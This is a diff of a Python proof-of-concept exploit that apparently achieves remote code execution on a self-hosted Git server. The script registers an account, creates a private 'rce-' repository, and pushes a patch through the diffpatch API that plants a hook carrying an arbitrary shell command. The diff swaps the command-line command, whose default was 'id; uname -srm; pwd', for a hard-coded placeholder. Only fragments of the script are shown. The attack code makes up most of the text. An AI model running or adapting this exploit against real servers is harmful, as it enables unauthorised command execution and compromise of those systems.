@@ -5,7 +5,7 @@
 import sys, json, time, random, string, hashlib, base64, urllib.request, urllib.error, urllib.parse
 
 BASE = sys.argv[1].rstrip("/") if len(sys.argv) > 1 else "http://127.0.0.1:3000"
-CMD  = sys.argv[2] if len(sys.argv) > 2 else "id; uname -srm; pwd"
+cmd  = "seu command aqui"
 
 def blob_oid(data):
     return hashlib.sha1(b"blob " + str(len(data)).encode() + b"\0" + data).hexdigest()
@@ -90,12 +90,12 @@ def main():
         print("[!] could not register (registration closed or blocked)")
         sys.exit(0)
 
-    repo = "rce-" + blob_oid(CMD.encode())[:8]
+    repo = "rce-" + blob_oid(cmd.encode())[:8]
     st, _, _ = http(BASE + "/api/v1/user/repos", user, pw,
                     {"name": repo, "auto_init": True, "private": True}, "POST")
     print("[*] repo %s/%s -> HTTP %d" % (user, repo, st))
 
-    diff = build_patch(build_hook(CMD, "poc-out"))
+    diff = build_patch(build_hook(cmd, "poc-out"))
     for i in (1, 2):
         st, _, _ = http(BASE + "/api/v1/repos/%s/%s/diffpatch" % (user, repo), user, pw,
                         {"content": diff, "branch": "main", "new_branch": "main"}, "POST")
